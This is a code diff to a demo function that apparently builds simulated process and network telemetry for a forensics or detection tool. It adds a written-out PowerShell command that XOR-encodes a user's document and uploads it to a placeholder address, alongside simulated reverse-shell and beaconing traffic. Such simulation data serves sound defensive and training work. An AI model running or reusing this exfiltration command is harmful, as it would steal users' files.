@@ -120,6 +120,15 @@ def demo():
     c.process(7402, "cmd.exe", r"C:\Windows\System32\cmd.exe", "cmd.exe /q", 7316, r"DEMO-PC\sam", 59.8)
     c.tcp("192.168.50.66", 7778, [(0, b"Microsoft Windows [Version 10.0.19045.1]\r\n\r\nC:\\Users\\sam\\Downloads>"), (1, b"whoami\r\n"),
                                   (0, b"whoami\r\ndemo-pc\\sam\r\n\r\nC:\\Users\\sam\\Downloads>"), (1, b"hostname\r\n"), (0, b"hostname\r\nDEMO-PC\r\n\r\nC:\\Users\\sam\\Downloads>")], 7402)
+    c.t = 72
+    c.process(3300, "explorer.exe", r"C:\Windows\explorer.exe", r"C:\Windows\explorer.exe", 3200, r"DEMO-PC\sam", -900)
+    c.tcp("192.168.50.66", 7777, [(1, bytes(range(255, 0, -1))), (0, b"\x91\x07\xee" * 40)], 3300)
+    c.t = 75
+    ps = r"powershell -Command $k=[Text.Encoding]::ASCII.GetBytes('demo'); $d=[IO.File]::ReadAllBytes('C:\Users\sam\Documents\recipes.txt'); " \
+         r"for($i=0;$i -lt $d.Length;$i++){$d[$i]=$d[$i] -bxor $k[$i % $k.Length]}; (New-Object Net.WebClient).UploadData('http://203.0.113.77:9443/drop','POST',$d)"
+    c.process(8204, "powershell.exe", r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", ps, 8811, r"DEMO-PC\sam", 74.6)
+    loot = bytes(b ^ b"demo"[i % 4] for i, b in enumerate(b"Grandma's secret soup recipe\n" * 20))
+    c.tcp(EVIL, 9443, [(0, b"POST /drop HTTP/1.1\r\nHost: 203.0.113.77:9443\r\nContent-Length: %d\r\n\r\n" % len(loot) + loot), (1, b"HTTP/1.1 200 OK\r\nContent-Length: 0\r\n\r\n")], 8204)
     for i in range(8):
         c.t = 80 + i * 10
         c.tcp(EVIL, 9001, [(0, b"\x05ping%d" % i), (1, b"\x02ok")], 7316)
